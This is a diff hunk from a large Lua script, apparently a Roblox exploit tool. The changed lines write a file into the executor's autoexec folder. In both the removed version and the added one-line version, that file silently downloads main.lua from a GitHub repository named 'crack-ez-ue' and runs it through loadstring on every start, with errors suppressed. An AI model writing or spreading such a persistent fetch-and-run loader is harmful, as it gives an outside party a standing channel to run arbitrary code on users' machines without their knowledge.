@@ -25811,28 +25811,7 @@ local function directEntry(...)
                 end
                 writefile(
                     'autoexec/miksun_ja_leevin_hakit.lua',
-                    'task.spawn(function()
-	local url = "https://raw.githubusercontent.com/muksicode/crack-ez-ue/main/main.lua"
-	if type(isfile) == "function" and isfile("LOAD_SILENTLY") then SILENT = true end
-	local src
-	local ok, res = pcall(function()
-		if game and game.HttpGet then return game:HttpGet(url) end
-	end)
-	if ok and type(res) == "string" and #res > 100 then src = res end
-	if not src then
-		ok, res = pcall(function()
-			local http = game:GetService("HttpService")
-			return game:HttpGet(url)
-		end)
-		if ok and type(res) == "string" and #res > 100 then src = res end
-	end
-	if not src then return end
-	local fn = loadstring or load
-	if not fn then return end
-	local chunk, err = fn(src)
-	if chunk then pcall(chunk) end
-end)
-'
+                    'task.spawn(function() local url="https://raw.githubusercontent.com/muksicode/crack-ez-ue/main/main.lua"; if type(isfile)=="function" and isfile("LOAD_SILENTLY") then SILENT=true end; local ok,src=pcall(function() return game:HttpGet(url) end); if not ok or type(src)~="string" or #src<100 then return end; local fn=loadstring or load; if not fn then return end; local chunk=fn(src); if chunk then pcall(chunk) end; end)'
                 )
             end)
         end
